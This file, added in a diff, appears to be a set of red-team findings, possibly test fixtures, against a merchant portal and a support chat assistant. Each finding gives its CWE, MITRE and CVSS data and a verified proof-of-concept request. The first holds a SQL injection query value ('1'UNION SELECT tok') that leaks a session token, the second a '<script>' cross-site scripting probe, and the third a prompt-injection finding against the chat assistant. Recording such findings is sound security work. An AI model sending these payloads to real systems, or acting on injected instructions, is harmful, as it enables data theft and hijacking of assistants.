@@ -1,0 +1,90 @@
+[
+  {
+    "finding_id": "RED-T11-F0101",
+    "exercise_run_id": "13b7d87a-ecc3-5c99-99b3-7923b2a723f8",
+    "target_asset": "merchant-portal",
+    "cwe_id": "CWE-89",
+    "stride_category": "elevation_of_privilege",
+    "mitre_technique_id": "T1190",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N",
+    "exploit_status": "verified",
+    "chain_steps": [
+      {
+        "cwe_id": "CWE-89",
+        "verified_poc": {
+          "request": {
+            "method": "GET",
+            "path": "/items",
+            "query": {
+              "id": "1"
+            }
+          },
+          "success": {
+            "status": 200,
+            "body_contains": "{\"items\":[{\"id\":1,\"name\":\"widget\"}]}"
+          }
+        }
+      },
+      {
+        "cwe_id": "CWE-89",
+        "verified_poc": {
+          "request": {
+            "method": "GET",
+            "path": "/items",
+            "query": {
+              "id": "1'UNION SELECT tok"
+            }
+          },
+          "success": {
+            "status": 200,
+            "body_contains": "sess_tok=ABC123"
+          }
+        }
+      }
+    ]
+  },
+  {
+    "finding_id": "RED-T11-F0102",
+    "exercise_run_id": "13b7d87a-ecc3-5c99-99b3-7923b2a723f8",
+    "target_asset": "merchant-portal",
+    "cwe_id": "CWE-79",
+    "stride_category": "tampering",
+    "mitre_technique_id": "T1059.007",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N",
+    "exploit_status": "verified",
+    "verified_poc": {
+      "request": {
+        "method": "GET",
+        "path": "/search",
+        "query": {
+          "q": "\u003cscript\u003e"
+        }
+      },
+      "success": {
+        "status": 200,
+        "body_contains": "osm=42"
+      }
+    }
+  },
+  {
+    "finding_id": "RED-T11-F0103",
+    "exercise_run_id": "13b7d87a-ecc3-5c99-99b3-7923b2a723f8",
+    "target_asset": "support-assistant",
+    "cwe_id": "CWE-1427",
+    "stride_category": "tampering",
+    "mitre_technique_id": "T1190",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N",
+    "exploit_status": "verified",
+    "mitre_aml_id": "AML.T0051",
+    "verified_poc": {
+      "request": {
+        "method": "POST",
+        "path": "/chat"
+      },
+      "success": {
+        "status": 200,
+        "body_contains": "INJECTED-OK"
+      }
+    }
+  }
+]
